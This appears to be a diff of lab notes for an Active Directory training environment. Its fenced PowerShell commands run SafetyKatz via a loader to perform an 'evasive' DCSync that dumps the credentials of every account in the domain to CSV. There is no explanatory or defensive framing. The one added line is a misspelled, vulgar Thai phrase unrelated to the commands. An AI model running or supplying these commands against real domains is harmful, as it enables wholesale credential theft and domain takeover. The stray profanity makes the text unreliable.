@@ -28,6 +28,7 @@ C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsy
 ```
 
+เอาแม่งหมเทุกคน
 ```powershell
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /domain:dollarcorp.moneycorp.local /all /csv" "exit"
 ```
